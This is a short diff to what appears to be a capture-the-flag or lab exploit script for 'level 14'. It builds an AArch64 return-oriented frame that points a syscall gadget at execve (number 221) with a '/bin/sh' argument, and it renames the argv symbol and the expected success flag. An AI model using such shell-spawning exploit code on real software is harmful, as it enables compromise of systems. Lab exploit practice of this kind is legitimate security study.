@@ -61,7 +61,7 @@ def run_level14() -> bool:
             pc=pie + elf.symbols["gadget_syscall"],
             sp=x29,
             regs={0: pie + elf.symbols["binsh"],
-                  1: pie + elf.symbols["argv_rop"],
+                  1: pie + elf.symbols["argv_lv14"],
                   2: 0,
                   8: 221},
         )
@@ -71,7 +71,7 @@ def run_level14() -> bool:
         io.shutdown("send")
         out = io.recvall(timeout=5).decode(errors="replace")
         print(out[-150:])
-        return "PWNED_ROP_AARCH64" in out
+        return "PWNED_ROP_AARCH64_LV14" in out
     return False
 
 
